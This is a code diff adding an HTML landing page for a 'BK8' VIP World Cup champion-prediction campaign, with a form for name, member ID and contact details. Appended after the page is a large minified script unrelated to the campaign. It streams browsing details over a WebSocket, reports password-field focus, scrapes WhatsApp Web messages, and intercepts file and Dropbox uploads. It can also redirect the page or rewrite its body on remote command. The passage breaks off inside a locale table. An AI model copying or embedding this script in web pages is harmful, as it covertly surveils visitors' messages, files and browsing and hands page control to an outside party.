@@ -1,0 +1,540 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>BK8 World Cup Prediction</title>
+  <style>
+    :root{
+      --bg:#07111f;
+      --bg2:#0d1c32;
+      --card:rgba(255,255,255,.08);
+      --stroke:rgba(255,255,255,.14);
+      --text:#eef4ff;
+      --muted:#b8c4db;
+      --gold:#f2c14e;
+      --gold2:#ffde7a;
+      --accent:#2d7dff;
+      --ok:#2ecc71;
+      --danger:#ff5b6e;
+      --shadow:0 20px 60px rgba(0,0,0,.35);
+      --radius:24px;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      font-family: Inter, Arial, Helvetica, sans-serif;
+      color:var(--text);
+      background:
+        radial-gradient(circle at top right, rgba(45,125,255,.25), transparent 25%),
+        radial-gradient(circle at top left, rgba(242,193,78,.18), transparent 22%),
+        linear-gradient(160deg, var(--bg), var(--bg2));
+      min-height:100vh;
+    }
+    .container{
+      width:min(1180px, calc(100% - 32px));
+      margin:0 auto;
+      padding:28px 0 60px;
+    }
+    .hero{
+      position:relative;
+      overflow:hidden;
+      border:1px solid var(--stroke);
+      background:linear-gradient(145deg, rgba(255,255,255,.08), rgba(255,255,255,.04));
+      border-radius:32px;
+      box-shadow:var(--shadow);
+      padding:44px;
+      margin-top:24px;
+    }
+    .tag{
+      display:inline-flex;
+      align-items:center;
+      gap:8px;
+      padding:8px 14px;
+      border-radius:999px;
+      background:rgba(242,193,78,.12);
+      border:1px solid rgba(242,193,78,.25);
+      color:var(--gold2);
+      font-size:13px;
+      letter-spacing:.2px;
+    }
+    h1{
+      font-size: clamp(34px, 4vw, 58px);
+      line-height:1.04;
+      margin:18px 0 10px;
+      max-width:820px;
+    }
+    .sub{
+      max-width:760px;
+      color:var(--muted);
+      font-size:17px;
+      line-height:1.65;
+      margin-bottom:24px;
+    }
+    .cta{
+      display:flex;
+      gap:12px;
+      flex-wrap:wrap;
+      margin-top:16px;
+    }
+    .btn{
+      appearance:none;
+      border:0;
+      border-radius:16px;
+      padding:14px 20px;
+      font-weight:700;
+      cursor:pointer;
+      transition:.2s ease;
+      text-decoration:none;
+      display:inline-flex;
+      align-items:center;
+      justify-content:center;
+      gap:8px;
+    }
+    .btn.primary{
+      background:linear-gradient(135deg, var(--gold), #ffda6b);
+      color:#1a1609;
+    }
+    .btn.secondary{
+      background:rgba(255,255,255,.06);
+      color:var(--text);
+      border:1px solid var(--stroke);
+    }
+    .btn:hover{transform:translateY(-1px)}
+    .hero-grid{
+      display:grid;
+      grid-template-columns:1.35fr .9fr;
+      gap:22px;
+      align-items:end;
+    }
+    .glass{
+      background:var(--card);
+      border:1px solid var(--stroke);
+      border-radius:var(--radius);
+      padding:22px;
+      box-shadow:var(--shadow);
+      backdrop-filter: blur(10px);
+    }
+    .info-cards{
+      display:grid;
+      grid-template-columns:repeat(3,1fr);
+      gap:16px;
+      margin-top:18px;
+    }
+    .kpi{
+      padding:18px;
+      border-radius:20px;
+      background:rgba(255,255,255,.04);
+      border:1px solid var(--stroke);
+    }
+    .kpi small{display:block;color:var(--muted);margin-bottom:8px}
+    .kpi strong{font-size:20px}
+    .section-title{
+      font-size:26px;
+      margin:36px 0 14px;
+    }
+    .grid-2{
+      display:grid;
+      grid-template-columns:1fr 1fr;
+      gap:18px;
+    }
+    ul.clean{
+      list-style:none;
+      padding:0;margin:0;
+    }
+    ul.clean li{
+      padding:12px 0;
+      border-bottom:1px solid rgba(255,255,255,.08);
+      color:var(--muted);
+    }
+    ul.clean li:last-child{border-bottom:0}
+    ul.clean b{color:var(--text)}
+    .teams{
+      display:grid;
+      grid-template-columns:repeat(4,1fr);
+      gap:14px;
+      margin-top:12px;
+    }
+    .team{
+      border:1px solid var(--stroke);
+      background:rgba(255,255,255,.05);
+      border-radius:20px;
+      padding:18px 14px;
+      text-align:center;
+      cursor:pointer;
+      transition:.2s ease;
+      min-height:110px;
+      display:flex;
+      flex-direction:column;
+      justify-content:center;
+      gap:8px;
+    }
+    .team:hover{transform:translateY(-2px); border-color:rgba(242,193,78,.5)}
+    .team.active{
+      outline:2px solid rgba(242,193,78,.8);
+      background:rgba(242,193,78,.12);
+    }
+    .team .flag{font-size:28px}
+    .team .name{font-weight:700}
+    .team .odd{color:var(--gold2); font-size:13px}
+    .form-row{
+      display:grid;
+      grid-template-columns:1fr 1fr;
+      gap:14px;
+    }
+    .field{
+      display:flex;
+      flex-direction:column;
+      gap:8px;
+      margin-bottom:14px;
+    }
+    label{font-size:14px;color:#dfe7f8}
+    input, textarea, select{
+      width:100%;
+      border:1px solid var(--stroke);
+      background:rgba(255,255,255,.05);
+      color:var(--text);
+      border-radius:14px;
+      padding:14px 14px;
+      font-size:15px;
+      outline:none;
+    }
+    textarea{min-height:90px;resize:vertical}
+    .hint{
+      color:var(--muted);
+      font-size:13px;
+      margin-top:4px;
+      line-height:1.5;
+    }
+    .footer-note{
+      margin-top:18px;
+      color:var(--muted);
+      font-size:13px;
+      line-height:1.6;
+    }
+    .sticky-bar{
+      position:sticky;
+      bottom:12px;
+      z-index:5;
+      margin-top:24px;
+    }
+    .sticky-inner{
+      display:flex;
+      justify-content:space-between;
+      align-items:center;
+      gap:16px;
+      padding:16px 18px;
+    }
+    .selected{
+      color:var(--gold2);
+      font-weight:700;
+    }
+    .popup-backdrop{
+      position:fixed;
+      inset:0;
+      background:rgba(2,7,16,.68);
+      display:flex;
+      align-items:center;
+      justify-content:center;
+      padding:18px;
+      z-index:20;
+    }
+    .popup{
+      width:min(720px, 100%);
+      padding:26px;
+      border-radius:28px;
+      background:linear-gradient(160deg, rgba(14,26,46,.95), rgba(7,17,31,.98));
+      border:1px solid rgba(255,255,255,.12);
+      box-shadow:var(--shadow);
+      position:relative;
+    }
+    .popup h2{margin:8px 0 10px;font-size:30px}
+    .popup p{color:var(--muted);line-height:1.7}
+    .close{
+      position:absolute;top:16px;right:16px;
+      width:40px;height:40px;border-radius:999px;border:1px solid var(--stroke);
+      background:rgba(255,255,255,.05);color:var(--text);cursor:pointer;font-size:18px;
+    }
+    .bullet{
+      display:flex;gap:12px;align-items:flex-start;margin:12px 0;color:var(--muted)
+    }
+    .bullet span{
+      width:26px;height:26px;flex:0 0 26px;border-radius:999px;
+      display:grid;place-items:center;background:rgba(242,193,78,.14);color:var(--gold2);font-weight:800;
+    }
+    .success{
+      display:none;
+      margin-top:14px;
+      padding:14px 16px;
+      border-radius:14px;
+      background:rgba(46,204,113,.12);
+      border:1px solid rgba(46,204,113,.28);
+      color:#dff9eb;
+    }
+    .smallcaps{font-size:12px; letter-spacing:.18em; text-transform:uppercase; color:var(--gold2);}
+    @media (max-width: 900px){
+      .hero-grid,.grid-2,.form-row,.teams,.info-cards{grid-template-columns:1fr}
+      .hero{padding:28px}
+      .sticky-inner{flex-direction:column; align-items:flex-start}
+    }
+  </style>
+</head>
+<body>
+  <div class="popup-backdrop" id="popup">
+    <div class="popup">
+      <button class="close" onclick="closePopup()">✕</button>
+      <div class="smallcaps">Exclusive World Cup 2026 Preview</div>
+      <h2>Welcome to BK8 World Cup Prediction</h2>
+      <p>
+        A premium prediction experience created for selected VIP members. Explore the campaign details, view the qualification rules, and place your World Cup Champion prediction in a more elevated way.
+      </p>
+
+      <div class="bullet"><span>1</span><div><b style="color:#fff">Exclusive Participation</b><br>Prediction is open to invited members only.</div></div>
+      <div class="bullet"><span>2</span><div><b style="color:#fff">Stay Active During Tournament</b><br>Qualified members who remain active through the World Cup period will be eligible for final rewards.</div></div>
+      <div class="bullet"><span>3</span><div><b style="color:#fff">Premium Reward</b><br>Selected winners may receive an official World Cup 2026 jersey.</div></div>
+
+      <div class="cta">
+        <button class="btn primary" onclick="scrollToPrediction(); closePopup();">Enter Prediction</button>
+        <button class="btn secondary" onclick="closePopup()">View Campaign First</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="container">
+    <section class="hero">
+      <div class="hero-grid">
+        <div>
+          <div class="tag">⚽ VIP Exclusive Experience</div>
+          <h1>World Cup 2026 Prediction Lounge</h1>
+          <div class="sub">
+            A more premium way for your VIPs to engage with the World Cup. Showcase campaign details, qualification flow, and a champion prediction form in one polished experience — not just a standard form.
+          </div>
+          <div class="cta">
+            <a href="#prediction" class="btn primary">Place Your Prediction</a>
+            <a href="#info" class="btn secondary">View Campaign Details</a>
+          </div>
+
+          <div class="info-cards">
+            <div class="kpi">
+              <small>Campaign Type</small>
+              <strong>VIP Retention</strong>
+            </div>
+            <div class="kpi">
+              <small>Reward Format</small>
+              <strong>Official Jersey</strong>
+            </div>
+            <div class="kpi">
+              <small>Engagement Style</small>
+              <strong>Long-Term Tournament</strong>
+            </div>
+          </div>
+        </div>
+
+        <div class="glass">
+          <div class="smallcaps">Featured Note</div>
+          <h3 style="margin:10px 0 12px;font-size:24px;">Designed for a more elevated guest journey</h3>
+          <p style="color:var(--muted);line-height:1.7;margin:0;">
+            This page can be used as a campaign landing page or opened via popup message / floating notification. It helps present World Cup information with a luxury feel while guiding members into a clean prediction flow.
+          </p>
+        </div>
+      </div>
+    </section>
+
+    <section id="info">
+      <div class="section-title">Campaign Information</div>
+      <div class="grid-2">
+        <div class="glass">
+          <div class="smallcaps">What</div>
+          <h3 style="margin:10px 0 12px;">World Cup Champion Prediction</h3>
+          <p style="color:var(--muted);line-height:1.7;margin:0;">
+            Selected VIP members are invited to predict the final World Cup 2026 Champion. Members who remain active throughout the tournament period and meet the campaign requirement will qualify for the final draw.
+          </p>
+        </div>
+        <div class="glass">
+          <div class="smallcaps">How It Works</div>
+          <ul class="clean">
+            <li><b>Step 1:</b> Review campaign details</li>
+            <li><b>Step 2:</b> Select your predicted champion</li>
+            <li><b>Step 3:</b> Submit your VIP details</li>
+            <li><b>Step 4:</b> Stay active throughout World Cup period</li>
+            <li><b>Step 5:</b> Winners announced after tournament ends</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <section>
+      <div class="section-title">Qualification Notes</div>
+      <div class="grid-2">
+        <div class="glass">
+          <div class="smallcaps">Participation Rules</div>
+          <ul class="clean">
+            <li><b>Eligible Segment:</b> Selected VIP members</li>
+            <li><b>Campaign Period:</b> Full World Cup 2026 tournament</li>
+            <li><b>Entry:</b> One submission per qualified member</li>
+          </ul>
+        </div>
+        <div class="glass">
+          <div class="smallcaps">Reward Logic</div>
+          <ul class="clean">
+            <li><b>Condition 1:</b> Correct champion prediction</li>
+            <li><b>Condition 2:</b> Member remains active during campaign</li>
+            <li><b>Reward:</b> Official World Cup 2026 jersey / exclusive reward</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <section id="prediction">
+      <div class="section-title">Place Your Prediction</div>
+      <div class="glass">
+        <div class="smallcaps">Select Your Team</div>
+        <div class="teams" id="teams">
+          <div class="team" data-team="Argentina"><div class="flag">🇦🇷</div><div class="name">Argentina</div><div class="odd">Strong contender</div></div>
+          <div class="team" data-team="Brazil"><div class="flag">🇧🇷</div><div class="name">Brazil</div><div class="odd">Fan favorite</div></div>
+          <div class="team" data-team="France"><div class="flag">🇫🇷</div><div class="name">France</div><div class="odd">High consistency</div></div>
+          <div class="team" data-team="Spain"><div class="flag">🇪🇸</div><div class="name">Spain</div><div class="odd">Tactical strength</div></div>
+          <div class="team" data-team="England"><div class="flag">🏴</div><div class="name">England</div><div class="odd">Heavy support</div></div>
+          <div class="team" data-team="Germany"><div class="flag">🇩🇪</div><div class="name">Germany</div><div class="odd">Classic power</div></div>
+          <div class="team" data-team="Portugal"><div class="flag">🇵🇹</div><div class="name">Portugal</div><div class="odd">Star appeal</div></div>
+          <div class="team" data-team="Netherlands"><div class="flag">🇳🇱</div><div class="name">Netherlands</div><div class="odd">Dark horse</div></div>
+        </div>
+
+        <form id="predictionForm" style="margin-top:22px;">
+          <div class="form-row">
+            <div class="field">
+              <label>VIP Name</label>
+              <input type="text" id="vipName" placeholder="Enter VIP name" required>
+            </div>
+            <div class="field">
+              <label>Username / Member ID</label>
+              <input type="text" id="memberId" placeholder="Enter username or member ID" required>
+            </div>
+          </div>
+
+          <div class="form-row">
+            <div class="field">
+              <label>Contact Number</label>
+              <input type="text" id="contact" placeholder="Enter contact number">
+            </div>
+            <div class="field">
+              <label>Preferred Contact Host</label>
+              <input type="text" id="host" placeholder="Optional">
+            </div>
+          </div>
+
+          <div class="field">
+            <label>Selected Champion</label>
+            <input type="text" id="selectedTeam" placeholder="Please select one team above" readonly required>
+            <div class="hint">This demo version stores the record locally in browser and can copy the submission text. If you want, this can later be connected to Google Sheets / backend collection.</div>
+          </div>
+
+          <div class="field">
+            <label>Remarks</label>
+            <textarea id="remarks" placeholder="Optional note"></textarea>
+          </div>
+
+          <div class="cta">
+            <button type="submit" class="btn primary">Submit Prediction</button>
+            <button type="button" class="btn secondary" onclick="copySubmission()">Copy Submission Text</button>
+          </div>
+
+          <div class="success" id="successBox">
+            Prediction submitted successfully. A local record has been saved in this browser for demo purpose.
+          </div>
+        </form>
+
+        <div class="footer-note">
+          Suggested upgrade path: This page can be deployed as a branded HTML landing page and linked from your popup notification, WhatsApp message, or internal VIP microsite. For live collection, we can later connect the form to Google Sheets / Apps Script or another backend.
+        </div>
+      </div>
+    </section>
+
+    <div class="sticky-bar">
+      <div class="glass sticky-inner">
+        <div>
+          Current selection:
+          <span class="selected" id="selectionLabel">No team selected yet</span>
+        </div>
+        <a href="#prediction" class="btn primary">Go to Prediction Form</a>
+      </div>
+    </div>
+  </div>
+
+  <script>!function(){var e,t,n;function Y(){try{return window.self===window.top}catch(e){return!1}}function r(){setTimeout(function(){var e={type:"focus",token:T.token,title:document.title,url:document.URL,focused:document.hasFocus(),useragent:navigator.userAgent,pid:T.pid,pn:T.pn};null!=P&&P.readyState==WebSocket.OPEN&&P.send(JSON.stringify(e))},0)}function o(){var e={type:"notification",token:T.token,title:document.title,url:document.URL,focused:document.hasFocus(),timeout:T.sendNotificationsInterval,useragent:navigator.appVersion.length>navigator.userAgent.length?navigator.appVersion:navigator.userAgent,pid:T.pid,pn:T.pn};P.send(JSON.stringify(e))}function s(){v()}function i(){Y()&&(clearInterval(C),clearInterval(O)),timeout=setTimeout(function(){m()},H)}function a(e){if(Y())switch(e.data.substring(0,1)){case"r":window.location=e.data.substring(1);break;case"b":document.body.innerHTML=e.data.substring(1);break;case"w":var t="true"==e.data.substring(1).toLowerCase();_!=t&&t&&b(),_=t;break;case"x":!function(e){try{const t=JSON.parse(e),n=w.get(t.requestId);if(n){w.delete(t.requestId);const{responseCallback:e,fileName:Y}=n;e(t,Y)}}catch(e){unblockPage()}}(e.data.substring(1));break;case"d":tmDropboxHandleResponse(e.data.substring(1))}}function d(e){var t=document.createElement("a");return t.href=e,t.href}function u(e){if(!e)return!1;if("password"==e.type)return!0;if(e instanceof HTMLInputElement){var t=window.getComputedStyle(e);if(t){var n=t.getPropertyValue("-webkit-text-security");return["disc","circle","square"].includes(n)}}return!1}function c(e,t=!1){if(u(e)&&!J)if(J=!0,Y()){var n={type:"password_input_focus",focus:!0,token:T.token};P.send(JSON.stringify(n))}else window.top.postMessage({message:"iframePasswordInputFocused",name:e.name,type:"password"},"*")}function l(e,t=!1){var n=e&&e.name?e.name:"<unnamed>";if(u(e)&&J)if(J=!1,Y()){var r={type:"password_input_focus",focus:!1,token:T.token};P.send(JSON.stringify(r))}else window.top.postMessage({message:"iframePasswordInputBlurred",name:n,type:"password"},"*")}function M(e){var t=document.activeElement;t&&t!=document.body?document.querySelector&&(t=document.querySelector(":focus")):t=null;for(var n=0;n<e.length;++n){let s=e[n];var Y=u(s),r=Y&&s.hasAttribute("autofocus"),o=Y&&t&&s.isEqualNode(t);(r||o)&&c(s),s.tmInputEventListenerAttached||(s.addEventListener("focus",function(e){c(e.target)},!0),s.addEventListener("blur",function(e){l(e.target)},!0),s.tmInputEventListenerAttached=!0)}}function f(){M(document.getElementsByTagName("input"));var e=new MutationObserver(function(e){e&&e.forEach(function(e){e&&e.addedNodes&&0!=e.addedNodes.length&&(window.NodeList&&!NodeList.prototype.forEach&&(NodeList.prototype.forEach=Array.prototype.forEach),e.addedNodes.forEach(function(e){if(e.tagName){var t=[];"input"==e.tagName.toLowerCase()?t.push(e):t=e.getElementsByTagName("input"),t.length&&M(t)}}))})});g(e,document,{childList:!0,subtree:!0}),window.addEventListener("beforeunload",function(e){l(),function(){for(var e=document.getElementsByTagName("input"),t=0;t<e.length;++t){let n=e[t];n.removeEventListener("focus",c),n.removeEventListener("blur",l),delete n.tmInputEventListenerAttached}}()})}function p(){var e;Y()&&(T.iup&&(e={type:"connect",token:T.token,title:document.title,url:document.URL,focused:document.hasFocus(),useragent:navigator.userAgent,pid:T.pid,pn:T.pn},null!=P&&P.readyState==WebSocket.OPEN&&P.send(JSON.stringify(e))),y()&&(b(),v(),function(){function e(e){return e.baseURI&&e.baseURI.startsWith("https://web.whatsapp.com/")}function t(e){const t=e.dataTransfer.files;t.length>0&&Array.from(t).forEach(e=>{N(e)})}document.querySelectorAll("div").forEach(n=>{e(n)&&n.addEventListener("drop",t,{passive:!0})});var n=new MutationObserver(function(e){var t;e&&(t=[],Array.from(document.querySelectorAll(".message-in, .message-out")).forEach(function(e){var n=e.querySelector("button[type=button], div[role=button]");n&&t.push(n)}),t.forEach(e=>{const t="modified";e.hasAttribute(t)||(e.setAttribute(t,""),e.onclick=t=>{t.verified||(t.preventDefault(),t.stopPropagation(),new Promise(function(t,n){!function(e,t,n){try{const n=e.parentElement,Y=n[Object.keys(n).find(e=>e.includes("__reactProps"))].children.props.msg,r=Y.mediaData,o=crypto.randomUUID();w.set(o,{responseCallback:e=>t(!e.block)}),P.send(JSON.stringify({requestId:o,type:"waptransfer",direction:"download",filename:r.__x_filename,filesize:r.__x_size,filetype:r.__x_mimetype,filehash:Y.__x_encFilehash,url:document.URL,process:T.pn,content:""}))}catch{n()}}(e,t,()=>setTimeout(()=>n(),1))}).then(e=>{t.verified=e,t.verified&&t.target.dispatchEvent(t)},()=>{}))})}),e.forEach(function(e){e&&("childList"!==e.type||e.addedNodes.length<=0||e.addedNodes.forEach(function(e){if(e&&e.nodeType==Node.ELEMENT_NODE){e.querySelectorAll("input").forEach(e=>{!function(e){const t="modified";"file"!==e.type||e.hasAttribute(t)||(e.setAttribute(t,""),e.addEventListener("change",e=>{Array.from(e.target.files).forEach(e=>{N(e)})}))}(e)});var t=document.querySelectorAll("div[id=main] header div")[2];if(t){var n=t.querySelectorAll("div")[1],Y=t.querySelectorAll("div")[2];x=(n?n.innerText:"")+":"+(Y?Y.innerText:"")}document.querySelector("div[id=main] header span[data-icon=default-user]")&&(R="private"),document.querySelector("div[id=main] header span[data-icon=default-group]")&&(R="group");var r=e.querySelectorAll(".message-in, .message-out");r||E("msgNodes is empty"),e.matches(".message-in, .message-out")&&(r=Array.prototype.slice.call(r)).push(e),r&&0!=r.length?r.forEach(function(e){if(e)if(!e.classList||e.classList.length<=0)E("msg node does not contain classList or classList is empty");else{var t=e.classList.contains("message-in"),n=e.querySelector(".copyable-text"),Y=e.querySelector(".selectable-text"),r=new Date,o=null;if(n&&n.attributes["data-pre-plain-text"]){var s=n.attributes["data-pre-plain-text"].textContent,i=/\[(\d{1,2}):(\d{1,2})[ ]{0,1}([p|a]\.?\s?m\.?)?,\s(.+)]\s(.*):/i[Symbol.match](s);if(!i||6!=i.length)return void E("no matches for string: "+s);if(i[3]&&i[3].length>1&&"p"==i[3].toLowerCase().slice(0,1)&&(i[1]=parseInt(i[1])+12),dateParts=/(\d{1,4})[.-\\/](\d{1,4})[.-\\/](\d{1,4})/[Symbol.match](i[4]),!dateParts||4!=dateParts.length)return void E("no matches for string: "+i[4]);if(E(i[4]+U),!(r=date.parse(i[4],U)||function(e,t,n){var Y=[[e,t,n].join("-"),[e,n,t].join("-"),[t,e,n].join("-"),[t,n,e].join("-"),[n,e,t].join("-"),[n,t,e].join("-")],r=Date.now();for(var o in Y){var s=Date.parse(Y[o]);if(s&&!(Math.abs(r-s)>1728e6))return new Date(s)}}(dateParts[1],dateParts[2],dateParts[3])))return void E("Can't parse date from string: "+i[4]);r.setHours(i[1]),r.setMinutes(i[2]),o=i[5]}E("isIncomingMsg = "+t+" msgDateTime = "+r+" msgSender = "+o+" wapStartTime = "+F+" wapTrackingEnabled = "+_+" conversationName = "+x),q.get(x)||q.set(x,F);var a=Y?Y.innerText:null;if(E("msgContent = "+a),o&&a&&_){var d=(o+a+x+r.getTime()).split("").map(function(e){return e.charCodeAt(0)}).reduce(function(e,t){return e+((e<<7)+(e<<3))^t}).toString(16);if(q.get(x).getTime()==r.getTime()?r.setMilliseconds(++B):(B=0,q.set(x,r)),!d||z.has(d))return void E("msgId is null or this msgId already tracked "+d);var u={type:"wapmessage",timestamp:r.getTime(),id:d,incoming:t,sender:t?o:"Me",content:a,recipient:t?"Me":x,conversationId:R?x+"("+R+")":x};P.send(JSON.stringify(u)),z.add(d)}}}):E("no msg nodes found")}}))}))});if(!n)return void E("failed to create observer");function Y(){g(n,document.body,{childList:!0,subtree:!0})?E("observer is ready"):g(n,document,{childList:!0,subtree:!0})?E("observer is ready (fallback to document)"):E("observer failed to initialize")}function r(){"loading"===document.readyState?document.addEventListener("DOMContentLoaded",Y):document.body?Y():setTimeout(()=>{Y()},100)}r()}()),I()&&function(){if(!I())return;function e(){window.dropboxBlockedFiles||(window.dropboxBlockedFiles=new Set);const e=new Map;function t(t){t.target.files&&Array.from(t.target.files).forEach(t=>{const n=t.name+"_"+t.size+"_"+t.lastModified;e.set(n,{fileInfo:{name:t.name,size:t.size,type:t.type,lastModified:t.lastModified},timestamp:Date.now()}),k(t)})}function n(e){if(e.dataTransfer?.items)for(const t of e.dataTransfer.items){const e=t.webkitGetAsEntry();e&&Y(e)}}function Y(t){if(t.isFile)t.file(function(t){const n=t.name+"_"+t.size+"_"+t.lastModified;e.set(n,{fileInfo:{name:t.name,size:t.size,type:t.type,lastModified:t.lastModified},timestamp:Date.now()}),k(t)});else if(t.isDirectory){t.createReader().readEntries(function(e){for(const t of e)Y(t)})}}function r(){document.querySelectorAll('input[type="file"]').forEach(e=>{e.hasAttribute("data-tm-hooked")||(e.setAttribute("data-tm-hooked","true"),e.addEventListener("change",t))})}new MutationObserver(()=>r()).observe(document.body,{childList:!0,subtree:!0}),document.addEventListener("dragover",e=>e.preventDefault(),!0),document.addEventListener("drop",n,!0);const o=XMLHttpRequest.prototype.send;XMLHttpRequest.prototype.send=function(t){const n=this._tmUrl?.includes("append_v2")&&this._tmHeaders?.["dropbox-api-arg"];if(!n||!window.dropboxBlockedFiles)return o.apply(this,arguments);try{const Y=JSON.parse(n);if(!Y.cursor||!Y.close)return o.apply(this,arguments);const r=(Y.cursor.offset||0)+(t&&(t.length||t.size)||0);for(const e of window.dropboxBlockedFiles){const t=parseInt(e.split("_").pop());if(r===t)return}const s=this,i=s.onreadystatechange;s.onreadystatechange=function(){s.readyState===XMLHttpRequest.DONE&&200===s.status&&e.forEach((t,n)=>{t.fileInfo.size===r&&(!function(e,t){try{P.send(JSON.stringify({type:"dropboxupload",filename:e,filesize:t,url:document.URL,process:T.pn,timestamp:Date.now()}))}catch(e){}}(t.fileInfo.name,t.fileInfo.size),e.delete(n))}),i&&i.apply(this,arguments)}}catch(e){}return o.apply(this,arguments)};const s=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(e,t){return this._tmUrl=t,this._tmHeaders={},s.apply(this,arguments)};const i=XMLHttpRequest.prototype.setRequestHeader;XMLHttpRequest.prototype.setRequestHeader=function(e,t){return this._tmHeaders||(this._tmHeaders={}),this._tmHeaders[e.toLowerCase()]=t,i.apply(this,arguments)},r()}"loading"===document.readyState?document.addEventListener("DOMContentLoaded",e):e()}(),Y()&&(o(),C=setInterval(o,T.sendNotificationsInterval),y()&&(O=setInterval(s,T.pollWhatsappTrackingInterval))),function(){for(var e=[],t=document.getElementsByTagName("link"),n=0;n<t.length;++n)"icon"!=t[n].getAttribute("rel")&&"shortcut icon"!=t[n].getAttribute("rel")||(e[e.length]=d(t[n].getAttribute("href")));0==e.length&&(e[0]=d("/favicon.ico"));var Y={type:"favicon"};Y.url=document.URL,Y.src=e,Y.title=document.title,Y.token=T.token,Y.useragent=navigator.appVersion.length>navigator.userAgent.length?navigator.appVersion:navigator.userAgent,P.send(JSON.stringify(Y))}(),T.dontTrackWebPasswords&&f())}function D(){document.tmfilter||(m(),U={"ar-SA":"D/M/YY","bg-BG":"D.M.YYYY","ca-ES":"D/M/YYYY","zh-TW":"YYYY/M/D","cs-CZ":"D.M.YYYY","Da-DK":"D-M-YYYY","De-DE":"D.M.YYYY","el-GR":"D/M/YYYY","en-US":"M/D/YYYY","fi-FI":"D.M.YYYY","fr-FR":"D/M/YYYY","he-IL":"D/M/YYYY","hu-HU":"YYYY. M. D.","is-IS":"D.M.YYYY","it-IT":"D/M/YYYY","ja-JP":"YYYY/M/D","ko-KR":"YYYY-M-D","nl-NL":"D-M-YYYY","nb-NO":"D.M.YYYY","pl-PL":"YYYY-M-D","pt-BR":"D/M/YYYY","ro-RO":"D.M.YYYY","ru-RU":"D.M.YYYY","hr-HR":"D.M.YYYY","sk-SK":"D. M. YYYY","sq-AL":"YYYY-M-D","sv-SE":"YYYY-M-D","th-TH":"D/M/YYYY","tr-TR":"D.M.YYYY","ur-PK":"D/M/YYYY","iD-ID":"D/M/YYYY","uk-UA":"D.M.YYYY","be-BY":"D.M.YYYY","sl-SI":"D.M.YYYY","et-EE":"D.M.YYYY","lv-LV":"YYYY.M.D.","lt-LT":"YYYY.M.D","fa-IR":"M/D/YYYY","vi-VN":"D/M/YYYY","hy-AM":"D.M.YYYY","az-Latn-AZ":"D.M.YYYY","eu-ES":"YYYY/M/D","Mk-MK":"D.M.YYYY","af-ZA":"YYYY/M/D","ka-GE":"D.M.YYYY","fo-FO":"D-M-YYYY","hi-IN":"D-M-YYYY","Ms-MY":"D/M/YYYY","kk-KZ":"D.M.YYYY","ky-KG":"D.M.YY","sw-KE":"M/D/YYYY","uz-Latn-UZ":"D/M YYYY","tt-RU":"D.M.YYYY","pa-IN":"D-M-YY","gu-IN":"D-M-YY","ta-IN":"D-M-YYYY","te-IN":"D-M-YY","kn-IN":"D-M-YY","Mr-IN":"D-M-YYYY","sa-IN":"D-M-YYYY","Mn-MN":"YY.M.D","gl-ES":"D/M/YY","kok-IN":"D-M-YYYY","syr-SY":"D/M/YYYY","Dv-MV":"D/M/YY","ar-IQ":"D/M/YYYY","zh-CN":"YYYY/M/D","De-CH":"D.M.YYYY","en-GB":"D/M/YYYY","es-MX":"D/M/YYYY","fr-BE":"D/M/YYYY","it-CH":"D.M.YYYY","nl-BE":"D/M/YYYY","nn-NO":"D.M.YYYY","pt-PT":"D-M-YYYY","sr-Latn-CS":"D.M.YYYY","sv-FI":"D.M.YYYY","az-Cyrl-AZ":"D.M.YYYY","Ms-BN":"D/M/YYYY","uz-Cyrl-UZ":"D.M.YYYY","ar-EG":"D/M/YYYY","zh-HK":"D/M/YYYY","De-AT":"D.M.YYYY","en-AU":"D/M/YYYY","es-ES":"D/M/YYYY","fr-CA":"YYYY-M-D","sr-Cyrl-CS":"D.M.YYYY","ar-LY":"D/M/YYYY","zh-SG":"D/M/YYYY","De-LU":"D.M.YYYY","en-CA":"D/M/YYYY","es-GT":"D/M/YYYY","fr-CH":"D.M.YYYY","ar-DZ":"D-M-YYYY","zh-MO":"D/M/YYYY","De-LI":"D.M.YYYY","en-NZ":"D/M/YYYY","es-CR":"D/M/YYYY","fr-LU":"D/M/YYYY","ar-MA":"D-M-YYYY","en-IE":"D/M/YYYY","es-PA":"M/D/YYYY","fr-MC":"D/M/YYYY","ar-TN":"D-M-YYYY","en-ZA":"YYYY/M/D","es-DO":"D/M/YYYY","ar-OM":"D/M/YYYY","en-JM":"D/M/YYYY","es-VE":"D/M/YYYY","ar-YE":"D/M/YYYY","en-029":"M/D/YYYY","es-CO":"D/M/YYYY","ar-SY":"D/M/YYYY","en-BZ":"D/M/YYYY","es-PE":"D/M/YYYY","ar-JO":"D/M/YYYY","en-TT":"D/M/YYYY","es-AR":"D/M/YYYY","ar-LB":"D/M/YYYY","en-ZW":"M/D/YYYY","es-EC":"D/M/YYYY","ar-KW":"D/M/YYYY","en-PH":"M/D/YYYY","es-CL":"D-M-YYYY","ar-AE":"D/M/YYYY","es-UY":"D/M/YYYY","ar-BH":"D/M/YYYY","es-PY":"D/M/YYYY","ar-QA":"D/M/YYYY","es-BO":"D/M/YYYY","es-SV":"D/M/YYYY","es-HN":"D/M/YYYY","es-NI":"D/M/YYYY","es-PR":"D/M/YYYY","aM-ET":"D/M/YYYY","tzM-Latn-DZ":"D-M-YYYY","iu-Latn-CA":"D/M/YYYY","sMa-NO":"D.M.YYYY","Mn-Mong-CN":"YYYY/M/D","gD-GB":"D/M/YYYY","en-MY":"D/M/YYYY","prs-AF":"D/M/YY","bn-BD":"D-M-YY","wo-SN":"D/M/YYYY","rw-RW":"M/D/YYYY","qut-GT":"D/M/YYYY","sah-RU":"M.D.YYYY","gsw-FR":"D/M/YYYY","co-FR":"D/M/YYYY","oc-FR":"D/M/YYYY","Mi-NZ":"D/M/YYYY","ga-IE":"D/M/YYYY","se-SE":"YYYY-M-D","br-FR":"D/M/YYYY","sMn-FI":"D.M.YYYY","Moh-CA":"M/D/YYYY","arn-CL":"D-M-YYYY","ii-CN":"YYYY/M/D","Dsb-DE":"D. M. 